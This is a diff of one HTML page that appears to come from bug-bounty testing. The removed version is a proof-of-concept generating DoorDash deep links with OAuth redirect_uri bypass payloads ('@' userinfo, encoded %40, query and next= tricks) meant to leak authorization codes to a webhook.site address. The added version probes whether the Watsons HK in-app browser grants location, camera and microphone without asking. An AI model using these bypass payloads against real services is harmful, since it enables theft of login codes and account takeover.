@@ -1,87 +1,46 @@
-<!doctype html>
-<html>
-<head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>H1 verify - doordash redirect_uri</title>
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Watsons HK app check</title>
 <style>
-  body{font-family:system-ui,Arial,sans-serif;margin:16px;line-height:1.5;background:#0f0f0f;color:#eee}
-  h2{font-size:17px;margin:4px 0 8px}
-  h3{font-size:14px;color:#9cf;margin:18px 0 2px}
-  .how{font-size:12px;color:#bbb;background:#1a1a1a;border:1px solid #333;border-radius:8px;padding:10px;margin:8px 0}
-  input{width:100%;padding:10px;font-size:14px;box-sizing:border-box;background:#222;color:#eee;border:1px solid #444;border-radius:8px}
-  button{margin-top:8px;padding:10px 14px;font-size:14px;background:#2d7;color:#000;border:0;border-radius:8px}
-  #status{font-size:12px;color:#7d7;margin:6px 0}
-  a.b{display:block;padding:14px;margin:6px 0;border-radius:10px;text-decoration:none;font-size:14px;font-weight:600}
-  a.ctrl{background:#13301f;border:1px solid #2a6;color:#cfe}
-  a.main{background:#2a2a2a;border:1px solid #555;color:#ddd}
-  a.byp{background:#2a1515;border:1px solid #a44;color:#fbb}
-  .w{font-size:12px;color:#999;margin:0 0 6px}
-  .val{font-size:11px;color:#777;word-break:break-all}
-</style>
-</head>
-<body>
-<h2>DoorDash /auth/handoff/consent redirect_uri verify</h2>
-
-<div class="how">
-<b>How to use:</b> keep your webhook.site tab open on the laptop. Tap the buttons top to bottom. After each tap, look at the webhook inbox.<br><br>
-<b>Verdict:</b> a webhook request with <b>?code=</b> = BUG OPEN. Every button showing the DoorDash screen "Redirect Uri is not matching client file" and the webhook staying empty = BUG CLOSED.
-</div>
-
-<input id="r" oninput="gen()" value="https://webhook.site/a8587692-d266-41c7-90be-5a9fa8bb8016">
-<button onclick="gen()">Regenerate</button>
-<div id="status"></div>
-<div id="out"></div>
-
+body{font:16px/1.5 Arial,sans-serif;margin:0;padding:20px;color:#17212b;background:#fff;max-width:560px}
+h1{font-size:21px;margin:0 0 8px}a.btn,button{display:block;width:100%;box-sizing:border-box;margin:12px 0;padding:14px;font-size:16px;text-align:center;border:0;border-radius:8px;background:#1f3a4d;color:#fff;text-decoration:none}
+.row{border-top:1px solid #ccd5dc;padding:12px 0}.row b{display:block}.yes{color:#0a6b2d}.no{color:#a3201a}
+video{width:100%;max-height:220px;background:#000;display:none;margin-top:8px}small{color:#51606c}
+</style></head><body>
+<h1>Watsons HK app check</h1>
+<p>Own phone and own account only. This page shows results on the screen. It sends nothing anywhere.</p>
+<div id="start"><a class="btn" id="open" href="#">Open this page in the Watsons app</a>
+<small>Open this page in Chrome first, then tap the button.</small></div>
+<div id="tests" hidden>
+<div class="row"><b>1. Opened inside the app</b><span id="r1">Checking</span></div>
+<div class="row"><b>2. Location given with no question</b><span id="r2">Not run</span><button id="b2">Test location</button></div>
+<div class="row"><b>3. Camera given with no question</b><span id="r3">Not run</span><button id="b3">Test camera</button><video id="v" playsinline muted autoplay></video></div>
+<div class="row"><b>4. Microphone given with no question</b><span id="r4">Not run</span><button id="b4">Test microphone</button></div>
+<small>If a question appears, write down who asks: the phone (Android) or a web page.</small></div>
 <script>
-function enc(s){return encodeURIComponent(s);}
-var P='/auth/handoff/consent';
-var ALLOW='http://www.doordash.com/androidrules/';
-function dl(V){ return 'doordash://x'+P+'?redirect_uri='+enc(V)+'&dd_context=poc'; }
-
-function add(out,cls,label,when,V){
-  var a=document.createElement('a'); a.className='b '+cls; a.href=dl(V); a.textContent=label;
-  var w=document.createElement('div'); w.className='w'; w.textContent=when;
-  var v=document.createElement('div'); v.className='val'; v.textContent='redirect_uri = '+V;
-  out.appendChild(a); out.appendChild(w); out.appendChild(v);
+var $=function(i){return document.getElementById(i)};
+var q=new URLSearchParams(location.search), inapp=q.get('in')==='1';
+// "?in=1" matters: the app adds "&WaitingRoomAccessToken=" to the end of the address
+var self=location.origin+location.pathname+'?in=1';
+$('open').href='watsonshk://wtchk/INAPPURL/?url='+encodeURIComponent(self);
+function out(id,ok,t){$(id).className=ok?'yes':'no';$(id).textContent=t}
+if(inapp){
+  $('start').hidden=true;$('tests').hidden=false;
+  var wv=/; wv\)/.test(navigator.userAgent);
+  out('r1',wv,wv?'YES. This is the in-app browser.':'NO. This is a normal browser, not the app.');
 }
-function head(out,t){ var h=document.createElement('h3'); h.textContent=t; out.appendChild(h); }
-
-function gen(){
-  var R=(document.getElementById('r').value||'').trim();
-  var rest=R.replace(/^https?:\/\//,'');              // webhook.site/token
-  var out=document.getElementById('out'); out.innerHTML='';
-
-  head(out,'STEP 1 - control (tap first)');
-  add(out,'ctrl','C1  legit androidrules redirect',
-      'Should reach a consent / sign-in / androidrules page, NOT a 404 or Play Store. Proves the link routes.',
-      ALLOW);
-
-  head(out,'STEP 2 - baseline (should be rejected)');
-  add(out,'main','M1  plain external redirect',
-      'Expect "Redirect Uri is not matching client file". That is the server refusing your URL.',
-      R);
-
-  head(out,'STEP 3 - bypass attempts (the real test)');
-  add(out,'byp','B1  allowed string in query',
-      'Beats a naive "contains" check. Watch webhook for ?code=.',
-      R+'?x='+ALLOW);
-  add(out,'byp','B2  userinfo @ (real host = your webhook)',
-      'Beats a host check. Real destination is your webhook.',
-      'https://www.doordash.com@'+rest);
-  add(out,'byp','B3  userinfo @ + allowed string',
-      'Beats host AND contains checks together.',
-      'https://www.doordash.com@'+rest+'?x='+ALLOW);
-  add(out,'byp','B4  encoded @ (%40)',
-      'Parser-confusion variant of B2.',
-      'https://www.doordash.com%40'+rest);
-  add(out,'byp','B5  open-redirect next= on allowed path',
-      'Only works if androidrules itself forwards. Long shot.',
-      ALLOW+'?next='+R);
-
-  document.getElementById('status').textContent='Links ready. Tap C1 first, then M1, then B1-B5.';
-}
-gen();
-</script>
-</body>
-</html>
+function secs(t){return ((Date.now()-t)/1000).toFixed(1)+' s'}
+$('b2').onclick=function(){var t=Date.now();$('r2').textContent='Waiting';
+  navigator.geolocation.getCurrentPosition(function(p){
+    out('r2',true,'YES after '+secs(t)+'. About '+p.coords.latitude.toFixed(1)+', '+p.coords.longitude.toFixed(1)+' (rounded), accuracy '+Math.round(p.coords.accuracy)+' m');
+  },function(e){out('r2',false,'NO after '+secs(t)+'. '+e.message)},{enableHighAccuracy:true,timeout:20000})};
+function media(id,c){var t=Date.now();$(id).textContent='Waiting';
+  if(!navigator.mediaDevices){out(id,false,'NO. Page is not on https.');return}
+  navigator.mediaDevices.getUserMedia(c).then(function(s){
+    out(id,true,'YES after '+secs(t)+'. Stops by itself in 5 seconds. Nothing is recorded.');
+    if(c.video){$('v').style.display='block';$('v').srcObject=s}
+    setTimeout(function(){s.getTracks().forEach(function(x){x.stop()});$('v').style.display='none'},5000);
+  }).catch(function(e){out(id,false,'NO after '+secs(t)+'. '+e.name)})}
+$('b3').onclick=function(){media('r3',{video:true})};
+$('b4').onclick=function(){media('r4',{audio:true})};
+</script></body></html>
